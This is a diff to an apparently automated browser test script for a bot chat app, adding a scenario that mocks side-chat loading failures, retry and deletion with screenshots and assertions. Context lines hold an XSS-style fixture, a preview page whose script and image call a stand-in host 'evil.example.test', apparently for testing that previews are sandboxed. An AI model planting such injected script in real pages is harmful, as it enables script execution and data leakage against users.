@@ -561,6 +561,10 @@ try {
                         || message.location().url === `${origin}/api/spaces/${spaceId}/projects/${projectId}`)
                     && message.text().includes('503 (Service Unavailable)')) {
                     return;
+                } else if (current === 'side-chat-actions'
+                    && message.location().url === `${origin}/api/spaces/${spaceId}/bots/${botId}/side-chats`
+                    && message.text().includes('503 (Service Unavailable)')) {
+                    return;
                 } else if (current === 'connect-model-kinds-failed'
                     && message.location().url === `${origin}/api/model-provider-kinds`
                     && message.text().includes('503 (Service Unavailable)')) {
@@ -619,6 +623,10 @@ try {
                     body: '<!DOCTYPE html><html><body><h1 id="preview-heading">Quarterly report</h1><script>window.__ran = true; parent.document.title = "pwned"; fetch("https://evil.example.test/script");</script><img src="https://evil.example.test/beacon.png" onerror="window.__ran = true"></body></html>',
                 });
             });
+            let sideChatDeleted = false;
+            let sideChatReads = 0;
+            let finishSideChatRead;
+            const sideChatReadGate = new Promise(resolve => { finishSideChatRead = resolve; });
             await page.route('**/api/**', async route => {
                 const address = new URL(route.request().url()).pathname;
                 let body;
@@ -724,6 +732,19 @@ try {
                     body = current === 'bot-editor-limits'
                         ? { maxSteps: null, maxTokens: 5000000, maxDelegations: 2147483647, canRemoveUsageLimit: true }
                         : { maxSteps: 20, maxTokens: 10000, maxDelegations: 3 };
+                }
+                else if (address.endsWith(`/bots/${botId}/side-chats`)) {
+                    if (current === 'side-chat-actions' && ++sideChatReads === 1) {
+                        await sideChatReadGate;
+                        await route.fulfill({ status: 503, json: { title: 'The sample side chats could not load.' } });
+                        return;
+                    }
+                    body = { chats: current === 'side-chat-actions' && !sideChatDeleted ? [sideLinkThread] : [], older: null };
+                }
+                else if (address.endsWith(`/threads/${sideLinkThread.id}`) && method === 'DELETE') {
+                    sideChatDeleted = true;
+                    await route.fulfill({ status: 204 });
+                    return;
                 }
                 else if (address.endsWith(`/bots/${botId}/threads`)) {
                     body = current === 'conversation-links' ? [thread, sideLinkThread] : [thread];
@@ -1577,6 +1598,55 @@ try {
             const sideSource = page.getByRole('link', { name: /Sample side source,/ });
             await openByPointer(sideSource, 'side-chat-source');
             progress(`side chat source link by pointer ${width} ${theme}`);
+            current = 'side-chat-actions';
+            const tap = async (target, offset) => {
+                await target.waitFor({ state: 'visible' });
+                let bounds = await target.boundingBox();
+                for (let tries = 0; tries < 20; tries++) {
+                    await page.waitForTimeout(120);
+                    const next = await target.boundingBox();
+                    const settled = bounds && next && bounds.x === next.x && bounds.y === next.y;
+                    bounds = next;
+                    if (settled) {
+                        break;
+                    }
+                }
+                assert(bounds, 'The control has pointer bounds.');
+                await page.mouse.click(bounds.x + (offset ?? bounds.width / 2), bounds.y + bounds.height / 2);
+            };
+            const botSettings = page.getByRole('button', { name: 'Open Sample bot settings', exact: true });
+            await loadLinks();
+            await tap(botSettings, 24);
+            await page.waitForURL(`${origin}/bots/${botId}`);
+            await page.getByRole('textbox', { name: 'Instructions', exact: true }).waitFor({ state: 'attached' });
+            await loadLinks();
+            await tap(botSettings, 68);
+            await page.waitForURL(`${origin}/bots/${botId}`);
+            await loadLinks('/side');
+            const captureSideChats = name => page.screenshot({ path: path.join(pictures, `${name}-${width}-${theme}.png`) });
+            await page.getByRole('button', { name: 'Loading side chats', exact: true }).waitFor({ state: 'visible' });
+            await captureSideChats('side-chats-loading');
+            finishSideChatRead();
+            const trySideChats = page.getByRole('button', { name: 'Try again', exact: true });
+            await trySideChats.waitFor({ state: 'visible' });
+            await captureSideChats('side-chats-error');
+            await tap(trySideChats);
+            const deleteRow = page.getByRole('button', { name: 'Delete Sample side chat', exact: true });
+            await tap(deleteRow);
+            await tap(page.getByRole('button', { name: 'Keep it', exact: true }));
+            assert.equal(sideChatDeleted, false, 'Keeping the chat preserves it.');
+            await page.getByRole('link', { name: /Sample side chat/ }).click();
+            await page.waitForURL(`${origin}/talk/${botId}/side/${sideLinkThread.id}`);
+            await tap(page.getByRole('button', { name: 'More side chat actions', exact: true }));
+            await tap(page.getByRole('menuitem', { name: 'Delete side chat', exact: true }));
+            await page.getByRole('button', { name: 'Keep it', exact: true }).waitFor({ state: 'visible' });
+            await captureSideChats('side-chat-delete');
+            await tap(page.getByRole('button', { name: 'Delete side chat', exact: true }));
+            await page.waitForURL(`${origin}/talk/${botId}/side`);
+            assert.equal(sideChatDeleted, true, 'Confirming the deletion removes the side chat.');
+            await deleteRow.waitFor({ state: 'hidden' });
+            await captureSideChats('side-chats-empty');
+            progress(`side chat actions ${width} ${theme}`);
             current = 'conversation-status';
             await loadLinks();
             await checkConversationStatus(page, width, theme);
